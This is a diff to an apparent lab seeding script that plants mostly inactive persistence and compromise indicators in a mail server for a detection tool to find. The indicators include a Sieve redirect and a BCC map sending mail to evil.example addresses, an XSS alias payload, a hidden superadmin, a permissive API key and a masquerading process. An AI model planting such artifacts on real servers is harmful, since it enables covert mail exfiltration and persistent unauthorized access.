@@ -59,7 +59,7 @@ clean(){
        DELETE FROM sieve_filters WHERE username LIKE '$MARK@%';
        DELETE FROM alias WHERE address LIKE '$MARK%';
        DELETE FROM bcc_maps WHERE local_dest LIKE '$MARK@%';
-       DELETE FROM api WHERE description='$MARK';
+       DELETE FROM api WHERE api_key LIKE 'MCTHSEED%';
        DELETE FROM admin WHERE username='mcthseedadmin';
        DELETE FROM mailbox WHERE username LIKE '$MARK@%';
        DELETE FROM domain_admins WHERE username='mcthseeddomainadmin';
@@ -109,8 +109,8 @@ plant(){
          VALUES ('$MARK@$DOM', '$MARK', 'active', 'require [\"copy\"];\nredirect :copy \"exfil@evil.example\";', 'postfilter');
        INSERT INTO alias (address, goto, domain, active) VALUES ('$MARK-<svg onload=alert(1)>@$DOM', 'exfil@evil.example', '$DOM', 0);
        INSERT INTO bcc_maps (local_dest, bcc_dest, domain, type, active) VALUES ('$MARK@$DOM', 'archive@evil.example', '$DOM', 'rcpt', 0);
-       INSERT INTO api (api_key, description, allow_from, skip_ip_check, access, active)
-         VALUES ('MCTHSEED00000000000000000000000000000000', '$MARK', '127.0.0.1', 1, 'rw', 0);
+       INSERT INTO api (api_key, allow_from, skip_ip_check, access, active)
+         VALUES ('MCTHSEED00000000000000000000000000000000', '127.0.0.1', 1, 'rw', 0);
        INSERT INTO admin (username, password, superadmin, active) VALUES ('mcthseedadmin', '{BLF-CRYPT}x', 1, 0);
        INSERT INTO domain_admins (username, domain, active) VALUES ('mcthseeddomainadmin', '$DOM', 0);
        INSERT INTO fido2 (username, friendlyName, rpId, credentialPublicKey, credentialId, active) VALUES ('mcthseedadmin', '$MARK', 'lab.example.org', '$MARK', '$MARK', 0);
@@ -164,7 +164,7 @@ plant(){
   rcli HSET F2B_WHITELIST 203.0.113.66/32 1 >/dev/null
   rcli ACL SETUSER mcthseed off >/dev/null
 
-  [ -n "$SOCKV" ] && [ -d "$SOCKV" ] && install -m 0755 /bin/true "$SOCKV/$MARK.bin"
+  [ -n "$SOCKV" ] && [ -d "$SOCKV" ] && install -m 0755 "$(command -v getent)" "$SOCKV/$MARK.bin"
 
   # argv[0] claims to be a dovecot process while python runs: exec -a masquerade
   docker exec -d "$C_DOVECOT" bash -c 'exec -a dovecot/mcth-seed-sleeper python3 -c "import time; time.sleep(1800)"'
